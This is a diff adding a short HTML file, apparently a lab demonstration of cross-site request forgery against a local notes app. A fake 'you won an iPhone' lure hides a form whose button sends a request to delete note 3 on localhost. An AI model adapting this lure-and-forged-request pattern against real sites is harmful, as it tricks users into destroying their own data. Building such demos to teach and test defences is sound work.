@@ -1,0 +1,16 @@
+<!-- ataques/ataque.html -->
+<html>
+<body>
+    <div style="text-align: center; margin-top: 50px; font-family: Arial;">
+        <h1 style="color: red;">¡Felicidades! Ganaste un iPhone.</h1>
+        <p>Haz clic abajo para reclamar tu premio:</p>
+        
+        <form id="csrf-attack" method="GET" action="http://localhost:8000/notas/eliminar.php">
+            <input type="hidden" name="id" value="3"> 
+            <button type="submit" style="padding: 10px 20px; background: gold; cursor: pointer;">
+                RECLAMAR PREMIO
+            </button>
+        </form>
+    </div>
+</body>
+</html>
